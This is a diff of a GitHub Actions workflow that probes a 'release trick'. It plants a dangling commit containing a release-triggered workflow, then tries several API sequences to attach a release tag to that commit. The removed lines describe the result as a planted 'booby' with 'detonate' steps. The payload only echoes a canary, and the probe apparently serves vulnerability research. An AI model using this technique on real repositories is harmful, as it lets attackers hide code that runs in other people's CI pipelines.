@@ -13,26 +13,24 @@ jobs:
       GH_TOKEN: ${{ github.token }}
       REPO: ${{ github.repository }}
     steps:
-      - name: install via release trick
+      - name: enumerate release-trick variants
         shell: bash
         run: |
-          set -euo pipefail
+          set -uo pipefail
 
           RAND=$(openssl rand -hex 4)
           CANARY="probe-${RAND}"
-          TAG="t-${RAND}"
-          echo "canary=${CANARY}"
 
+          # --- plant the dangling commit (shared across variants) ---
           MAIN_SHA=$(gh api "/repos/${REPO}/git/refs/heads/main" --jq '.object.sha')
           MAIN_TREE=$(gh api "/repos/${REPO}/git/commits/${MAIN_SHA}" --jq '.tree.sha')
-
           DOTGH=$(gh api "/repos/${REPO}/git/trees/${MAIN_TREE}" --jq '.tree[]|select(.path==".github").sha // empty')
           WFTREE=""
           if [ -n "${DOTGH}" ]; then
             WFTREE=$(gh api "/repos/${REPO}/git/trees/${DOTGH}" --jq '.tree[]|select(.path=="workflows").sha // empty')
           fi
 
-          YAML=$(printf 'name: %s\non:\n  release:\n    types: [edited, deleted]\njobs:\n  fire:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo FIRED-%s\n' "${CANARY}" "${CANARY}")
+          YAML=$(printf 'name: %s\non:\n  release:\n    types: [edited, deleted, published, released, created]\njobs:\n  fire:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo FIRED-%s\n' "${CANARY}" "${CANARY}")
 
           BLOB=$(jq -nc --arg c "${YAML}" '{content:$c,encoding:"utf-8"}' \
             | gh api "/repos/${REPO}/git/blobs" --input - --jq '.sha')
@@ -46,69 +44,95 @@ jobs:
                 '{tree:[{path:$p,mode:$m,type:$t,sha:$s}]}'
             fi
           }
-
           NEWWF=$(mktree_add "${WFTREE}" "${CANARY}.yml" 100644 blob "${BLOB}" \
             | gh api "/repos/${REPO}/git/trees" --input - --jq '.sha')
           NEWGH=$(mktree_add "${DOTGH}" workflows 040000 tree "${NEWWF}" \
             | gh api "/repos/${REPO}/git/trees" --input - --jq '.sha')
           NEWTOP=$(mktree_add "${MAIN_TREE}" .github 040000 tree "${NEWGH}" \
             | gh api "/repos/${REPO}/git/trees" --input - --jq '.sha')
-
-          SHA=$(jq -nc --arg t "${NEWTOP}" --arg p "${MAIN_SHA}" --arg m "probe ${RAND}" \
+          DSHA=$(jq -nc --arg t "${NEWTOP}" --arg p "${MAIN_SHA}" --arg m "probe ${RAND}" \
             '{tree:$t,parents:[$p],message:$m}' \
             | gh api "/repos/${REPO}/git/commits" --input - --jq '.sha')
-          echo "dangling_commit=${SHA}"
+          echo "dangling_commit=${DSHA}"
 
-          # Try to create the release attached to the dangling commit
-          set +e
-          CREATE_OUT=$(gh api "/repos/${REPO}/releases" \
+          run_variant() {
+            local label="$1"; shift
+            echo "==== variant: ${label} ===="
+            OUT=$("$@" 2>&1); RC=$?
+            echo "rc=${RC}"
+            echo "${OUT}" | head -c 2000
+            echo
+            if [ ${RC} -eq 0 ]; then
+              RID=$(echo "${OUT}" | jq -r '.id // empty' 2>/dev/null)
+              URL=$(echo "${OUT}" | jq -r '.html_url // empty' 2>/dev/null)
+              echo "::notice::${label} SUCCEEDED rid=${RID} url=${URL}"
+              # cleanup
+              [ -n "${RID}" ] && gh api --method DELETE "/repos/${REPO}/releases/${RID}" >/dev/null 2>&1 || true
+              return 0
+            fi
+            return ${RC}
+          }
+
+          echo "### variant results" >> "$GITHUB_STEP_SUMMARY"
+
+          # Variant A: POST release directly with target_commitish=<dangling SHA>, non-draft
+          TAG="ta-${RAND}"
+          run_variant "A: POST direct SHA non-draft" \
+            gh api "/repos/${REPO}/releases" \
+              -f tag_name="${TAG}" \
+              -f name="probe ${RAND} A" \
+              -f target_commitish="${DSHA}" \
+              -F draft=false
+          RC_A=$?
+          echo "- A (POST direct SHA non-draft): rc=${RC_A}" >> "$GITHUB_STEP_SUMMARY"
+
+          # Variant B: POST release with target_commitish=<dangling SHA> as DRAFT, then PATCH draft=false
+          TAG="tb-${RAND}"
+          OUT=$(gh api "/repos/${REPO}/releases" \
             -f tag_name="${TAG}" \
-            -f name="probe ${RAND} - delete" \
+            -f name="probe ${RAND} B" \
+            -f target_commitish="${DSHA}" \
+            -F draft=true 2>&1); RC=$?
+          echo "variant B create rc=${RC}"
+          echo "${OUT}" | head -c 2000; echo
+          if [ ${RC} -eq 0 ]; then
+            RID=$(echo "${OUT}" | jq -r '.id')
+            OUT2=$(gh api --method PATCH "/repos/${REPO}/releases/${RID}" -F draft=false 2>&1); RC2=$?
+            echo "variant B publish rc=${RC2}"
+            echo "${OUT2}" | head -c 2000; echo
+            [ -n "${RID}" ] && gh api --method DELETE "/repos/${REPO}/releases/${RID}" >/dev/null 2>&1 || true
+            echo "- B (draft with SHA, then publish): create=${RC} publish=${RC2}" >> "$GITHUB_STEP_SUMMARY"
+          else
+            echo "- B (draft with SHA): create rc=${RC}" >> "$GITHUB_STEP_SUMMARY"
+          fi
+
+          # Variant C: original three-step — POST draft target=main, PATCH target=SHA, PATCH draft=false
+          TAG="tc-${RAND}"
+          OUT=$(gh api "/repos/${REPO}/releases" \
+            -f tag_name="${TAG}" \
+            -f name="probe ${RAND} C" \
             -f target_commitish=main \
-            -F draft=true 2>&1)
-          CREATE_RC=$?
-          set -e
-          echo "create_rc=${CREATE_RC}"
-          echo "create_out=${CREATE_OUT}"
-          if [ ${CREATE_RC} -ne 0 ]; then
-            echo "::error::release creation failed — contents:write apparently insufficient here"
-            echo "result=install_blocked_at_release_create" >> "$GITHUB_STEP_SUMMARY"
-            exit 2
+            -F draft=true 2>&1); RC=$?
+          echo "variant C create rc=${RC}"
+          echo "${OUT}" | head -c 2000; echo
+          RID_C=""
+          RC2=""
+          RC3=""
+          if [ ${RC} -eq 0 ]; then
+            RID_C=$(echo "${OUT}" | jq -r '.id')
+            OUT2=$(gh api --method PATCH "/repos/${REPO}/releases/${RID_C}" -f target_commitish="${DSHA}" 2>&1); RC2=$?
+            echo "variant C patch target rc=${RC2}"
+            echo "${OUT2}" | head -c 2000; echo
+            OUT3=$(gh api --method PATCH "/repos/${REPO}/releases/${RID_C}" -F draft=false 2>&1); RC3=$?
+            echo "variant C publish rc=${RC3}"
+            echo "${OUT3}" | head -c 2000; echo
+            [ -n "${RID_C}" ] && gh api --method DELETE "/repos/${REPO}/releases/${RID_C}" >/dev/null 2>&1 || true
           fi
-          RID=$(echo "${CREATE_OUT}" | jq -r '.id')
-          echo "release_id=${RID}"
+          echo "- C (classic 3-step): create=${RC} patch_target=${RC2} publish=${RC3}" >> "$GITHUB_STEP_SUMMARY"
 
-          set +e
-          PATCH1=$(gh api --method PATCH "/repos/${REPO}/releases/${RID}" -f target_commitish="${SHA}" 2>&1)
-          PATCH1_RC=$?
-          set -e
-          echo "patch1_rc=${PATCH1_RC}"
-          echo "patch1_out=${PATCH1}"
-          if [ ${PATCH1_RC} -ne 0 ]; then
-            echo "::error::PATCH target_commitish rejected — install blocked here"
-            echo "result=install_blocked_at_target_commitish" >> "$GITHUB_STEP_SUMMARY"
-            exit 3
-          fi
+          # Cleanup any leftover tags
+          for T in "ta-${RAND}" "tb-${RAND}" "tc-${RAND}"; do
+            gh api --method DELETE "/repos/${REPO}/git/refs/tags/${T}" >/dev/null 2>&1 || true
+          done
 
-          set +e
-          PATCH2=$(gh api --method PATCH "/repos/${REPO}/releases/${RID}" -F draft=false 2>&1)
-          PATCH2_RC=$?
-          set -e
-          echo "patch2_rc=${PATCH2_RC}"
-          echo "patch2_out=${PATCH2}"
-          if [ ${PATCH2_RC} -ne 0 ]; then
-            echo "::error::publish rejected — install blocked at publish"
-            echo "result=install_blocked_at_publish" >> "$GITHUB_STEP_SUMMARY"
-            exit 4
-          fi
-
-          REL_URL=$(echo "${PATCH2}" | jq -r '.html_url')
-          echo "::notice::install succeeded — booby planted at tag ${TAG}, release ${REL_URL}"
-          echo "## install succeeded" >> "$GITHUB_STEP_SUMMARY"
-          echo "" >> "$GITHUB_STEP_SUMMARY"
-          echo "- canary: \`${CANARY}\`" >> "$GITHUB_STEP_SUMMARY"
-          echo "- release: ${REL_URL}" >> "$GITHUB_STEP_SUMMARY"
-          echo "- tag: \`${TAG}\` points at dangling commit \`${SHA}\`" >> "$GITHUB_STEP_SUMMARY"
-          echo "" >> "$GITHUB_STEP_SUMMARY"
-          echo "### to detonate" >> "$GITHUB_STEP_SUMMARY"
-          echo "Delete or edit the release above **through the GitHub UI or another identity** (GITHUB_TOKEN-triggered events do not spawn runs). Then check the Actions tab for a run named \`${CANARY}\`." >> "$GITHUB_STEP_SUMMARY"
+          exit 0
